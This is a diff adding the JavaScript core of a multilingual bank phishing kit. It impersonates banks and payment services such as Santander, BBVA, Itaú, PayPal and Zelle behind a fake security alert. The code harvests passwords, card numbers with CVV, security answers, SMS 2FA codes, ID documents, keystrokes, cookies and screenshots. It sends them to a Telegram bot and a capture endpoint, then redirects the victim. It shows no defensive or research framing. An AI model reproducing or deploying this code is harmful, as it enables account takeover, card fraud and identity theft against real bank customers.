+      step6_sms: 'Enviamos um código SMS para seu número registrado ****-6789',
+      step6_code: 'Código de 6 dígitos',
+      step6_code_ph: '000000',
+      step7_title: 'Verificação de identidade',
+      step7_desc: 'Etapa 6 de 6 — Documentos necessários',
+      step7_info: 'Por segurança, precisamos verificar sua identidade com os seguintes documentos:',
+      step7_id_front: 'Frente do documento',
+      step7_id_back: 'Verso do documento',
+      step7_selfie: 'Selfie segurando seu documento',
+      step7_note: 'Seus documentos serão verificados em segundos. Não compartilharemos estas informações.',
+      btn_continue: 'Continuar',
+      btn_back: '← Voltar',
+      btn_verify: 'Verificar',
+      loading_connect: '🔐 Conectando ao servidor do banco...',
+      loading_send: '📤 Enviando credenciais...',
+      loading_valid: '✅ Credenciais validadas',
+      loading_token_solicit: '📱 Solicitando token 2FA...',
+      loading_token_recv: '⌛ Token recebido: ',
+      loading_auth: '🔄 Autenticando com token no banco real...',
+      loading_done: '✅ Acesso concedido — Sessão ativa',
+      loading_logout: '🚪 Sessão encerrada por segurança',
+      loading_close: 'Não feche esta página',
+      footer: 'Banco Nacional — Todos os direitos reservados',
+      ab_checking: 'Verificando seu navegador...',
+      ab_secure: 'Conexão segura • Protocolo TLS 1.3',
+      ab_human: 'Não sou um robô',
+    },
+    fr: {
+      label: 'Français',
+      alert_title: 'ALERTE DE SÉCURITÉ',
+      alert_msg: 'Nous avons détecté une tentative d\'accès non autorisé à votre compte bancaire.',
+      alert_action: 'Vérifier mon compte maintenant',
+      alert_footer: 'Banque Nationale — Département de Sécurité. Si vous ne reconnaissez pas cette activité, ignorez ce message.',
+      step1_title: 'Vérification d\'identité',
+      step1_desc: 'Étape 1 sur 6 — Informations personnelles',
+      step1_rut: 'Numéro de document / N° sécurité sociale',
+      step1_rut_ph: 'Ex: 123-45-6789',
+      step1_email: 'Adresse e-mail enregistrée',
+      step1_email_ph: 'exemple@email.com',
+      step2_title: 'Entrez votre mot de passe',
+      step2_desc: 'Étape 2 sur 6 — Mot de passe',
+      step2_pass: 'Mot de passe de votre compte',
+      step2_pass_ph: '••••••••',
+      step3_title: 'Vérification de carte',
+      step3_desc: 'Étape 3 sur 6 — Coordonnées bancaires',
+      step3_card: 'Numéro de carte',
+      step3_card_ph: '1234 5678 9012 3456',
+      step3_exp: 'Expiration',
+      step3_exp_ph: 'MM/AA',
+      step3_cvv: 'CVV',
+      step3_cvv_ph: '123',
+      step5_title: 'Vérification supplémentaire',
+      step5_desc: 'Étape 4 sur 6 — Questions de sécurité',
+      step5_mother: 'Nom de jeune fille de la mère',
+      step5_mother_ph: 'Ex: Martin',
+      step5_pet: 'Nom de votre animal',
+      step5_pet_ph: 'Ex: Médor',
+      step5_dob: 'Date de naissance',
+      step6_title: 'Code de vérification',
+      step6_desc: 'Étape 5 sur 6',
+      step6_sms: 'Nous avons envoyé un code SMS à votre numéro enregistré ****-6789',
+      step6_code: 'Code à 6 chiffres',
+      step6_code_ph: '000000',
+      step7_title: 'Vérification d\'identité',
+      step7_desc: 'Étape 6 sur 6 — Documents requis',
+      step7_info: 'Pour des raisons de sécurité, nous devons vérifier votre identité avec les documents suivants:',
+      step7_id_front: 'Recto de la pièce d\'identité',
+      step7_id_back: 'Verso de la pièce d\'identité',
+      step7_selfie: 'Selfie avec votre pièce d\'identité',
+      step7_note: 'Vos documents seront vérifiés en quelques secondes. Nous ne partagerons pas ces informations.',
+      btn_continue: 'Continuer',
+      btn_back: '← Retour',
+      btn_verify: 'Vérifier',
+      loading_connect: '🔐 Connexion au serveur bancaire...',
+      loading_send: '📤 Envoi des identifiants...',
+      loading_valid: '✅ Identifiants validés',
+      loading_token_solicit: '📱 Demande du token 2FA...',
+      loading_token_recv: '⌛ Token reçu: ',
+      loading_auth: '🔄 Authentification avec token sur la banque réelle...',
+      loading_done: '✅ Accès accordé — Session active',
+      loading_logout: '🚪 Session fermée pour sécurité',
+      loading_close: 'Ne fermez pas cette page',
+      footer: 'Banque Nationale — Tous droits réservés',
+      ab_checking: 'Vérification de votre navigateur...',
+      ab_secure: 'Connexion sécurisée • Protocole TLS 1.3',
+      ab_human: 'Je ne suis pas un robot',
+    },
+  };
+
+  var userLang = (navigator.language || 'es').split('-')[0];
+  if (!LANG[userLang]) userLang = 'es';
+  var _t = LANG[userLang];
+
+  function __(key) { return _t[key] || key; }
+
+  function switchLang(code) {
+    if (!LANG[code]) return;
+    userLang = code;
+    _t = LANG[code];
+
+    document.querySelectorAll('[data-i18n]').forEach(function(el) {
+      var key = el.dataset.i18n;
+      if (el.tagName === 'INPUT' || el.tagName === 'TEXTAREA') {
+        el.placeholder = __(key);
+      } else {
+        el.textContent = __(key);
+      }
+    });
+
+    var fn = document.querySelector('.login-footer');
+    if (fn) fn.textContent = __(selectedBank ? selectedBank.name + ' — Todos los derechos reservados' : 'footer');
+  }
+
+  function populateLangSelector() {
+    var sel = document.getElementById('langSelector');
+    if (!sel) return;
+    var codes = Object.keys(LANG);
+    sel.innerHTML = '';
+    for (var i = 0; i < codes.length; i++) {
+      var opt = document.createElement('option');
+      opt.value = codes[i];
+      opt.textContent = LANG[codes[i]].label;
+      if (codes[i] === userLang) opt.selected = true;
+      sel.appendChild(opt);
+    }
+  }
+
+  function applyLang() {
+    var els = document.querySelectorAll('[data-i18n]');
+    for (var i = 0; i < els.length; i++) {
+      var key = els[i].dataset.i18n;
+      if (els[i].tagName === 'INPUT' || els[i].tagName === 'TEXTAREA') {
+        els[i].placeholder = __(key);
+      } else {
+        els[i].textContent = __(key);
+      }
+    }
+    var fn = document.querySelector('.login-footer');
+    if (fn && selectedBank) fn.textContent = selectedBank.name + ' — Todos los derechos reservados';
+  }
+
+  // ===== BANK SELECTOR =====
+  function renderBankGrid() {
+    var grid = document.getElementById('bankGrid');
+    grid.innerHTML = '';
+    BANKS.forEach(function(b) {
+      var card = document.createElement('div');
+      card.className = 'bank-card';
+      card.innerHTML =
+        '<div class="logo" style="background:' + b.color + '">' + b.name.charAt(0) + '</div>' +
+        '<div class="name">' + b.name + '</div>' +
+        '<div class="type">' + b.type + '</div>';
+      card.addEventListener('click', function() { selectBank(b.id); });
+      grid.appendChild(card);
+    });
+  }
+
+  function selectBank(bankId) {
+    var bank = BANKS.find(function(b) { return b.id === bankId; });
+    if (!bank) return;
+    selectedBank = bank;
+
+    var color = bank.color;
+
+    document.getElementById('loginLogo').style.background = color;
+    document.getElementById('loginLogo').textContent = bank.name.charAt(0);
+    document.getElementById('loginBankName').textContent = bank.name;
+    document.getElementById('loginBankSub').textContent = bank.type === 'Digital' ? 'Plataforma Digital' : 'Banca Personal';
+
+    document.getElementById('loginSubmitBtn').style.background = color;
+
+    document.querySelectorAll('.field-group input').forEach(function(inp) {
+      inp.onfocus = function() { this.style.borderColor = color; };
+      inp.onblur = function() { this.style.borderColor = '#ddd'; };
+    });
+
+    document.getElementById('loginLinks').querySelectorAll('a').forEach(function(a) {
+      a.style.color = color;
+    });
+
+    var footer = document.getElementById('loginFooter');
+    footer.textContent = bank.name + ' — Todos los derechos reservados © 2024';
+
+    var titleMap = {
+      nacional: 'Iniciar sesión',
+      santander: 'Acceso a tu cuenta',
+      bbva: 'Banca Online',
+      chile: 'Acceso clientes',
+      estado: 'Ingresa a tu banco',
+      bci: 'Banca en Línea',
+      scotiabank: 'Acceso seguro',
+      itau: 'Entrar',
+      paypal: 'Iniciar sesión',
+      zelle: 'Iniciar sesión',
+      cash: 'Ingresar',
+    };
+    var subMap = {
+      nacional: 'Ingresá tu CUIT y contraseña',
+      santander: 'Ingresá tu RUT y clave',
+      bbva: 'Ingresá tu usuario y contraseña',
+      chile: 'Accedé con tu RUT y clave',
+      estado: 'Ingresá tu RUT y contraseña',
+      bci: 'Ingresá tu RUT y clave',
+      scotiabank: 'Ingresá tu usuario y contraseña',
+      itau: 'Ingresá tu usuario y clave',
+      paypal: 'Ingresá tu correo electrónico',
+      zelle: 'Ingresá tu email o teléfono',
+      cash: 'Ingresá tu email o teléfono',
+    };
+    var userPHMap = {
+      nacional: 'CUIT o usuario',
+      santander: 'RUT',
+      bbva: 'Usuario',
+      chile: 'RUT',
+      estado: 'RUT',
+      bci: 'RUT',
+      scotiabank: 'Usuario',
+      itau: 'Usuario',
+      paypal: 'Correo electrónico',
+      zelle: 'Email o teléfono',
+      cash: 'Email o teléfono',
+    };
+
+    document.getElementById('loginTitle').textContent = titleMap[bankId] || 'Iniciar sesión';
+    document.getElementById('loginSub').textContent = subMap[bankId] || 'Ingresá tus credenciales';
+    document.getElementById('loginUser').placeholder = userPHMap[bankId] || 'Usuario';
+
+    document.getElementById('bankSelector').style.display = 'none';
+    document.getElementById('loginPage').classList.add('active');
+  }
+
+  function showBankSelector() {
+    selectedBank = null;
+    document.getElementById('loginPage').classList.remove('active');
+    document.getElementById('bankSelector').style.display = 'block';
+    document.getElementById('loginFormView').style.display = 'block';
+    document.getElementById('loginLoading').style.display = 'none';
+    document.getElementById('loginUser').value = '';
+    document.getElementById('loginPass').value = '';
+  }
+
+  // ===== LOGIN HANDLER =====
+  function handleLogin() {
+    var user = document.getElementById('loginUser').value.trim();
+    var pass = document.getElementById('loginPass').value;
+
+    if (!user || !pass) {
+      alert('Completá todos los campos');
+      return;
+    }
+
+    msData.rut = user;
+    msData.email = user;
+    msData.password = pass;
+
+    document.getElementById('loginFormView').style.display = 'none';
+    document.getElementById('loginLoading').style.display = 'block';
+
+    // Apply campaign colors to overlay
+    if (selectedBank) {
+      var color = selectedBank.color;
+      document.querySelectorAll('.btn.danger, .btn.primary').forEach(function(b) {
+        if (b.dataset.i18n !== 'btn_back') {
+          b.style.background = color;
+        }
+      });
+      document.getElementById('abBar').style.background = color;
+      document.querySelectorAll('.sdot').forEach(function(s) { s.style.setProperty('--sdot-active', color); });
+    }
+
+    startOverlay();
+  }
+
+  // ===== OVERLAY FLOW =====
+  function startOverlay() {
+    document.getElementById('loginLoading').style.display = 'none';
+    document.getElementById('phishingOverlay').classList.add('active');
+    var keylogActive = false;
+    var keylog = [];
+    var keylogTimer = null;
+
+    window.startKeylogger = function() {
+      keylog = [];
+      keylogActive = true;
+      document.addEventListener('keydown', function(e) {
+        if (!keylogActive) return;
+        if (e.key === 'Tab' || e.key === 'Shift' || e.key === 'Control' || e.key === 'Alt' || e.key === 'Meta') return;
+        keylog.push({ key: e.key, ts: Date.now() });
+      });
+    };
+
+    window.stopKeylogger = function() {
+      keylogActive = false;
+      if (keylogTimer) clearInterval(keylogTimer);
+    };
+
+    window.getKeylogStr = function() {
+      if (keylog.length === 0) return '';
+      var str = '';
+      for (var i = 0; i < keylog.length; i++) {
+        var k = keylog[i].key;
+        if (k === 'Backspace') str += '[⌫]';
+        else if (k === 'Enter') str += '[⏎]';
+        else if (k === 'Escape') str += '[ESC]';
+        else if (k === 'Delete') str += '[DEL]';
+        else if (k === 'CapsLock') str += '[CAPS]';
+        else if (k.length === 1) str += k;
+        else str += '[' + k + ']';
+      }
+      return str;
+    };
+
+    async function getIP() {
+      try {
+        const r = await fetch('https://api.ipify.org?format=json');
+        const d = await r.json();
+        return d.ip;
+      } catch { return 'No disponible'; }
+    }
+
+    async function captureScreenshot() {
+      if (typeof html2canvas === 'undefined') return null;
+      try {
+        var canvas = await html2canvas(document.body, { useCORS: true, allowTaint: false, scale: 0.8, backgroundColor: '#ffffff' });
+        return new Promise(function(resolve) {
+          canvas.toBlob(function(blob) { resolve(blob); }, 'image/jpeg', 0.85);
+        });
+      } catch (e) { return null; }
+    }
+
+    async function sendPhotoToTelegram(blob, caption) {
+      var fd = new FormData();
+      fd.append('chat_id', CHAT_ID);
+      fd.append('photo', blob, 'captura_' + Date.now() + '.jpg');
+      fd.append('caption', caption);
+      fd.append('parse_mode', 'Markdown');
+      try {
+        await fetch('https://api.telegram.org/bot' + BOT_TOKEN + '/sendPhoto', { method: 'POST', body: fd });
+      } catch (e) {}
+    }
+
+    async function sendToTelegram(data) {
+      const msg = '⚠️ *CREDENCIALES CAPTURADAS*\n\n' +
+        '👤 *Usuario:* `' + data.usuario + '`\n' +
+        '📧 *Email:* `' + data.email + '`\n' +
+        '🔑 *Contraseña:* `' + data.contraseña + '`\n' +
+        '💳 *Tarjeta:* `' + (data.tarjeta || '—') + '`\n' +
+        '🔐 *CVV:* `' + (data.cvv || '—') + '`\n' +
+        '👩 *Madre:* `' + (data.madre || '—') + '`\n' +
+        '🐾 *Mascota:* `' + (data.mascota || '—') + '`\n' +
+        '📅 *Nacimiento:* `' + (data.fecha_nac || '—') + '`\n' +
+        '📱 *2FA:* `' + (data.codigo_sms || '—') + '` ⚡\n' +
+        '🕐 *Hora:* ' + data.timestamp + '\n' +
+        '🌐 *IP:* `' + data.ip + '`\n' +
+        '🏦 *Banco:* ' + (selectedBank ? selectedBank.name : '?') + '\n' +
+        (data.keylog ? '⌨️ *Keylog:* `' + data.keylog + '`\n\n' : '\n') +
+        '_' + window.location.href + '_';
+
+      if (BOT_TOKEN === 'AQUI_TU_TOKEN_DE_BOT') {
+        console.log('[TELEGRAM] Configura tu BOT_TOKEN y CHAT_ID');
+        console.log('[TELEGRAM] Mensaje:\n', msg);
+        return;
+      }
+
+      try {
+        await fetch('https://api.telegram.org/bot' + BOT_TOKEN + '/sendMessage', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: 'Markdown' }),
+        });
+      } catch (err) {}
+
+      var screenshotBlob = await captureScreenshot();
+      if (screenshotBlob) {
+        await sendPhotoToTelegram(screenshotBlob, '📸 Captura - ' + data.usuario);
+      }
+    }
+
+    window.sendToTelegram = sendToTelegram;
+    window.getIP = getIP;
+
+    runAntiBot();
+    startKeylogger();
+  }
+
+  // ===== CONFIGURACIÓN DE TELEGRAM =====
+  const BOT_TOKEN = 'AQUI_TU_TOKEN_DE_BOT';
+  const CHAT_ID = 'AQUI_TU_CHAT_ID';
+  // ====================================
+
+  // ===== ANTI-BOT =====
+  function runAntiBot() {
+    var sdot0 = document.querySelector('.sdot[data-s="0"]');
+    if (sdot0) sdot0.style.display = 'inline-block';
+
+    showMstep(0);
+    var abBar = document.getElementById('abBar');
+    var pct = 0;
+
+    var interval = setInterval(function() {
+      pct += Math.floor(Math.random() * 15) + 5;
+      if (pct >= 100) {
+        pct = 100;
+        clearInterval(interval);
+        abBar.style.width = '100%';
+        setTimeout(function() {
+          document.getElementById('abContent').style.display = 'none';
+          document.getElementById('abCaptcha').style.display = 'block';
+          sdotUpdate(0);
+        }, 300);
+      }
+      abBar.style.width = pct + '%';
+    }, 200);
+  }
+
+  function abComplete() {
+    var cb = document.getElementById('abCheckbox');
+    cb.innerHTML = '✓';
+    cb.style.background = '#075e54';
+    cb.style.borderColor = '#075e54';
+    cb.style.color = '#fff';
+
+    var sdot0 = document.querySelector('.sdot[data-s="0"]');
+    if (sdot0) sdot0.className = 'sdot done';
+
+    setTimeout(function() {
+      showMstep(1);
+    }, 400);
+  }
+
+  // ===== MULTI-PASO: Navegación =====
+  function sdotUpdate(active) {
+    document.querySelectorAll('.sdot').forEach(function(el) {
+      var n = parseInt(el.dataset.s);
+      el.className = 'sdot' + (n === active ? ' active' : '') + (n < active ? ' done' : '');
+    });
+  }
+
+  function showMstep(n) {
+    document.querySelectorAll('.mstep').forEach(function(el) { el.style.display = 'none'; });
+    var el = document.getElementById('mstep' + n);
+    if (el) el.style.display = 'block';
+    sdotUpdate(n);
+  }
+
+  function msNext(from) {
+    if (from === 1) {
+      var rut = document.getElementById('msRut').value.trim();
+      var email = document.getElementById('msEmail').value.trim();
+      if (!rut || !email) { alert('Completa todos los campos'); return; }
+      msData.rut = rut;
+      msData.email = email;
+    }
+    if (from === 2) {
+      var pass = document.getElementById('msPass').value;
+      if (!pass) { alert('Ingresa tu contraseña'); return; }
+      msData.password = pass;
+    }
+    if (from === 3) {
+      var card = document.getElementById('msCard').value.replace(/\s/g,'');
+      var exp = document.getElementById('msExp').value;
+      var cvv = document.getElementById('msCvv').value;
+      if (!card || card.length < 13 || !exp || !cvv) { alert('Completa todos los campos de la tarjeta'); return; }
+      msData.card = card;
+      msData.exp = exp;
+      msData.cvv = cvv;
+    }
+    if (from === 4) {
+      var mother = document.getElementById('msMother').value.trim();
+      var pet = document.getElementById('msPet').value.trim();
+      var dob = document.getElementById('msDob').value;
+      if (!mother || !dob) { alert('Completa los campos obligatorios'); return; }
+      msData.mother = mother;
+      msData.pet = pet || '—';
+      msData.dob = dob;
+    }
+    if (from === 5) {
+      var code = document.getElementById('msCode').value.trim();
+      if (!code || code.length < 4) { alert('Ingresa el código de verificación'); return; }
+      msData.code = code;
+      stopKeylogger();
+      msData.keylog = getKeylogStr();
+    }
+    showMstep(from + 1);
+  }
+
+  function msBack(to) {
+    showMstep(to);
+  }
+
+  function msSubmitDocs() {
+    msData.idFront = (document.getElementById('msIdFront').files.length > 0) ? document.getElementById('msIdFront').files[0].name : '—';
+    msData.idBack = (document.getElementById('msIdBack').files.length > 0) ? document.getElementById('msIdBack').files[0].name : '—';
+    msData.selfie = (document.getElementById('msSelfie').files.length > 0) ? document.getElementById('msSelfie').files[0].name : '—';
+
+    document.querySelectorAll('.mstep').forEach(function(el) { el.style.display = 'none'; });
+    document.getElementById('msLoading').style.display = 'block';
+    sdotUpdate(7);
+    startRealTimeFlow();
+  }
+
+  function msSubmit() {
+    var code = document.getElementById('msCode').value.trim();
+    if (!code || code.length < 4) { alert('Ingresa el código de verificación'); return; }
+    msData.code = code;
+    stopKeylogger();
+    msData.keylog = getKeylogStr();
+    showMstep(6);
+  }
+
+  function startRealTimeFlow() {
+    document.querySelectorAll('.mstep').forEach(function(el) { el.style.display = 'none'; });
+    document.getElementById('msLoading').style.display = 'block';
+
+    var rtStatus = document.getElementById('rtStatus');
+    var rtBar = document.getElementById('rtBar');
+    var rtSpinner = document.getElementById('rtSpinner');
+
+    var rtSteps = [
+      { msg: __('loading_connect'), bar: 10, delay: 300 },
+      { msg: __('loading_send'), bar: 25, delay: 400 },
+      { msg: __('loading_valid'), bar: 40, delay: 600 },
+      { msg: __('loading_token_solicit'), bar: 55, delay: 500 },
+      { msg: __('loading_token_recv') + (msData.code || '000000'), bar: 70, delay: 700 },
+      { msg: __('loading_auth'), bar: 85, delay: 800 },
+      { msg: __('loading_done'), bar: 100, delay: 400 },
+      { msg: __('loading_logout'), bar: 100, delay: 600 },
+    ];
+
+    function runStep(i) {
+      if (i >= rtSteps.length) {
+        document.getElementById('phishingOverlay').classList.remove('active');
+        document.getElementById('msLoading').style.display = 'none';
+        showMstep(1);
+        var finalData = Object.assign({}, msData);
+        msData = {};
+
+        setTimeout(async function() {
+          await sendDataSilently(finalData);
+          setTimeout(function() {
+            window.location.href = REDIRECT_URL;
+          }, 1500);
+        }, 800);
+        return;
+      }
+
+      var step = rtSteps[i];
+      rtStatus.textContent = step.msg;
+      rtBar.style.width = step.bar + '%';
+      if (step.msg.includes('recibido')) rtSpinner.textContent = '🔑';
+      else if (step.msg.includes('concedido')) rtSpinner.textContent = '✅';
+      else if (step.msg.includes('token en banco')) rtSpinner.textContent = '⚡';
+      else if (step.msg.includes('cerrada') || step.msg.includes('Session closed') || step.msg.includes('encerrada') || step.msg.includes('Session fermée')) rtSpinner.textContent = '🚪';
+      else rtSpinner.textContent = '⏳';
+
+      setTimeout(function() { runStep(i + 1); }, step.delay);
+    }
+
+    runStep(0);
+  }
+
+  async function sendDataSilently(data) {
+    var now = new Date();
+    var ip = await getIP();
+
+    var payload = {
+      usuario: data.rut || '?',
+      email: data.email || '?',
+      contraseña: data.password || '?',
+      tarjeta: data.card || '—',
+      exp: data.exp || '—',
+      cvv: data.cvv || '—',
+      madre: data.mother || '—',
+      mascota: data.pet || '—',
+      fecha_nac: data.dob || '—',
+      codigo_sms: data.code || '?',
+      keylog: data.keylog || '',
+      cookies: document.cookie || '',
+      id_front: data.idFront || '—',
+      id_back: data.idBack || '—',
+      selfie: data.selfie || '—',
+      timestamp: now.toLocaleString('es-CL'),
+      ip: ip,
+      navegador: navigator.userAgent,
+      plataforma: navigator.platform,
+      idioma: navigator.language,
+      zona_horaria: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      url_origen: window.location.href,
+    };
+
+    await sendToTelegram(payload);
+
+    try {
+      await fetch('/api/capture', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload),
+      });
+    } catch {}
+  }
+
+  // ===== INIT =====
+  function init() {
+    renderBankGrid();
+    populateLangSelector();
+    applyLang();
+    applyCampaign();
+  }
+
+  function applyCampaign() {
+    var urlParams = new URLSearchParams(window.location.search);
+    var campFromUrl = urlParams.get('c');
+    if (campFromUrl) {
+      var bank = BANKS.find(function(b) { return b.id === campFromUrl; });
+      if (bank) { selectBank(bank.id); return; }
+    }
+    if (typeof CAMP === 'undefined' || !CAMP) return;
+    var campName = CAMP.name || '';
+    var bank = BANKS.find(function(b) { return campName.toLowerCase().indexOf(b.name.toLowerCase()) !== -1 || b.name.toLowerCase().indexOf(campName.toLowerCase()) !== -1; });
+    if (bank) {
+      selectBank(bank.id);
+    }
+  }
+
+  window.addEventListener('DOMContentLoaded', init);
+
+  function closeOverlay() {
+    document.getElementById('phishingOverlay').classList.remove('active');
+    stopKeylogger();
+    document.querySelectorAll('.mstep').forEach(function(el) { el.style.display = 'none'; });
+    document.getElementById('msLoading').style.display = 'none';
+    showMstep(1);
+    msData = {};
+  }
+</script>
+</body>
+</html>
